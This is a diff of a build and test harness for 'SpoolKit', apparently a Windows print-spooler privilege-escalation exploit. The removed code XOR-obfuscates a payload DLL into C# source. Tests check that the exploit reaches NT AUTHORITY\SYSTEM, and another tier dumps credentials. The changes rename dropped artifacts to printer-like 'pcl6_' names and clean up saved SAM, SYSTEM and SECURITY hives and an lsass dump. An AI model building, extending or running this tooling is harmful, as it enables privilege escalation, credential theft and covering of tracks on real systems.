@@ -26,28 +26,15 @@ RESTORE = r'''
 reg delete "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PointAndPrint" /f | Out-Null
 '''
 CLEAN_FILES = r'''
-Remove-Item C:\Users\Public\~m.*, C:\Users\Public\~sam.save, C:\Users\Public\~sys.save, C:\Users\Public\~sec.save, C:\Users\Public\~lsass.dmp, C:\Users\Public\s????????.* -ErrorAction SilentlyContinue
+Remove-Item C:\Users\Public\~m.*, C:\Users\Public\~sam.save, C:\Users\Public\~sys.save, C:\Users\Public\~sec.save, C:\Users\Public\~lsass.dmp, C:\Users\Public\pcl6_????.* -ErrorAction SilentlyContinue
 '''
 
 
 def build():
     import payload_build
     payload_build.build()
-    data = open('payload/payload.dll', 'rb').read()
-    key = 0x3C
-    enc = bytes(b ^ key for b in data)
-    lines = [','.join(str(b) for b in enc[i:i + 24]) for i in range(0, len(enc), 24)]
-    with open('Payload.cs', 'w') as f:
-        f.write("// Auto-generated: embedded SpoolKit payload DLL (payload.dll), XOR-obfuscated.\n")
-        f.write("static class Payload\n{\n    static readonly byte[] Enc = new byte[]\n    {\n")
-        f.write(",\n".join('        ' + l for l in lines))
-        f.write("\n    };\n")
-        f.write(f"    const byte Key = 0x{key:02X};\n")
-        f.write("    public static byte[] Dll\n    {\n        get\n        {\n            var r = new byte[Enc.Length];\n            for (int i = 0; i < Enc.Length; i++) r[i] = (byte)(Enc[i] ^ Key);\n            return r;\n        }\n    }\n}\n")
-    subprocess.run(['mcs', '-out:SpoolKit.exe', '-r:System.ServiceProcess.dll',
-                    '-resource:drivers/LMUD1o40.cab,LexmarkCab.cab',
-                    'SpoolKit.cs', 'Payload.cs', 'Drivers.cs'], check=True)
-    print(f"built SpoolKit.exe ({os.path.getsize('SpoolKit.exe')} bytes, payload {len(data)} XOR 0x{key:02X})")
+    payload_build.build_csharp(cab='drivers/LMUD1o40.cab', mcs='mcs', out='SpoolKit.exe')
+    print(f"built SpoolKit.exe ({os.path.getsize('SpoolKit.exe')} bytes)")
 
 
 def upload():
@@ -123,7 +110,7 @@ def main():
     check('exploit classic exit=0', code == 0, f'exit={code}')
     check('exploit classic -> SYSTEM', 'nt authority\\system' in out.lower() or 'nt authority' in out.lower(), '')
     # auto-cleanup: no leftover artifacts
-    r = run('(Get-ChildItem C:\\Users\\Public -File | Where-Object { $_.Name -match "^~m\\\\.|^s[0-9a-f]{8}\\\\.|^~sam\\\\.|^~lsass" }).Count')
+    r = run('(Get-ChildItem C:\\Users\\Public -File | Where-Object { $_.Name -match "^~m\\\\.|^pcl6_[0-9a-f]{4}\\\\.|^~sam\\\\.|^~lsass" }).Count')
     check('auto-cleanup leaves no artifacts', '0' in r[0], r[0].strip())
 
     # ---- Tier 2: --dump-creds ----
